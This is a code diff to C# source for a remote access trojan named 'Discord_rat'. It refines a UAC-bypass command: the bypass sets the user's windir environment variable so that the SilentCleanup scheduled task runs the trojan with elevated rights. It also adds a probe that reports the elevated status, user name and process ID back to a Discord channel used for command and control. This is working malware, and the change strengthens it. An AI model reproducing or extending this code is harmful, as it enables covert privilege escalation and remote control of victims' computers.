@@ -328,7 +328,34 @@ namespace Discord_rat
                     // an unwritable log must not stop a build the operator allowed
                 }
             }
+            if (args.Length >= 3 && args[0] == "--elevation-probe")
+            {
+                // spawned by SilentCleanup through !uacbypass: report the truth and leave
+                ReportElevation(args[1]);
+                return;
+            }
             MainAsync().GetAwaiter().GetResult();
+        }
+        /// <summary>
+        /// Sends the real admin state from the elevated child. "Task created" is not
+        /// "elevated"; only the child's own token answers that.
+        /// </summary>
+        private static void ReportElevation(string channelId)
+        {
+            try
+            {
+                InitHttp();
+                bool elevated = new WindowsPrincipal(WindowsIdentity.GetCurrent())
+                    .IsInRole(WindowsBuiltInRole.Administrator);
+                string message = "uacbypass: elevated=" + elevated +
+                                 " | user=" + Environment.UserName +
+                                 " | pid=" + Process.GetCurrentProcess().Id;
+                Send_message(channelId, message).GetAwaiter().GetResult();
+            }
+            catch (Exception)
+            {
+                // the parent already reported the schedule; a dead probe has nothing to add
+            }
         }
         /// <summary>
         /// Debug-only console trace. Release builds are silent: a payload that prints its own
@@ -983,7 +1010,12 @@ namespace Discord_rat
         }
         public static async Task uacbypass(string path, string channelid)
         {
-            Environment.SetEnvironmentVariable("windir", '"' + path + '"' + " ;#", EnvironmentVariableTarget.User);
+            // SilentCleanup runs %windir%\system32\cleanmgr.exe through cmd, so a windir value
+            // that closes the quote and comments the rest runs our own binary instead. The
+            // probe arguments make the elevated copy report IsUserAnAdmin() back, which is the
+            // only proof that elevation actually happened.
+            Environment.SetEnvironmentVariable("windir",
+                '"' + path + '"' + " --elevation-probe " + channelid + " ;#", EnvironmentVariableTarget.User);
             var p = new Process
             {
                 StartInfo =
